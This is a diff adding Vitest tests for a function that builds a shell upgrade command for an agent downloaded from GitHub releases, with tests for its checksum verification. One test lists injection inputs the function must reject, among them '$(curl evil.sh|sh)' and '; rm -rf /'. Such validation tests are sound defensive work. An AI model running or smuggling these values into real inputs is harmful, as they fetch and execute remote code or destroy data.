@@ -2,7 +2,13 @@
 // SPDX-FileCopyrightText: 2026 Alexander Mohr
 
 import { describe, expect, it } from 'vitest'
-import { AUTOSTART_NOTES, installCommand, manualSteps, type InstallParams } from './installCommand'
+import {
+  AUTOSTART_NOTES,
+  installCommand,
+  manualSteps,
+  manualUpgradeCommand,
+  type InstallParams,
+} from './installCommand'
 import type { InstallTarget } from '../types/enrollment'
 
 const PARAMS: InstallParams = {
@@ -88,5 +94,45 @@ describe('AUTOSTART_NOTES', () => {
     expect(AUTOSTART_NOTES.linux).toContain('systemd')
     expect(AUTOSTART_NOTES.macos).toContain('launchd')
     expect(AUTOSTART_NOTES.windows).toContain('Windows service')
+  })
+})
+
+describe('manualUpgradeCommand', () => {
+  const command = manualUpgradeCommand('1.2.3') ?? ''
+
+  it.each(['1.2.3', '0.1.383', '1.2.3-rc.1', '1.2.3+abc_1'])('accepts the version %s', (v) => {
+    expect(manualUpgradeCommand(v)).toContain(`VERSION=${v}\n`)
+  })
+
+  it.each([
+    '',
+    '1.2.0$(curl evil.sh|sh)',
+    '1.2.0; rm -rf /',
+    '1.2.0 `id`',
+    '1.2.0\nsudo id',
+    '-1.2.0',
+    '../1.2.0',
+  ])('builds no command for the version %j, which is not a plain version token', (v) => {
+    expect(manualUpgradeCommand(v)).toBeNull()
+  })
+
+  it('downloads the Linux build of the version for the host architecture from GitHub', () => {
+    expect(command).toContain('VERSION=1.2.3')
+    expect(command).toContain('NAME="assimilate-agent-$VERSION-linux-$(uname -m)"')
+    expect(command).toContain('BASE=https://github.com/alexmohr/assimilate/releases/download')
+  })
+
+  it('tries the version release before the nightly prerelease', () => {
+    expect(command).toContain('for TAG in "v$VERSION" nightly; do')
+  })
+
+  it('installs and restarts only once the checksum matches', () => {
+    const lines = command.split('\n')
+    const check = lines.findIndex((l) => l.includes('sha256sum -c -'))
+    expect(lines[check]).toMatch(/\\$/)
+    expect(lines[check + 1]).toBe(
+      '  && sudo install -m 755 "$NAME" /usr/local/bin/assimilate-agent \\',
+    )
+    expect(lines[check + 2]).toBe('  && sudo systemctl restart assimilate-agent')
   })
 })
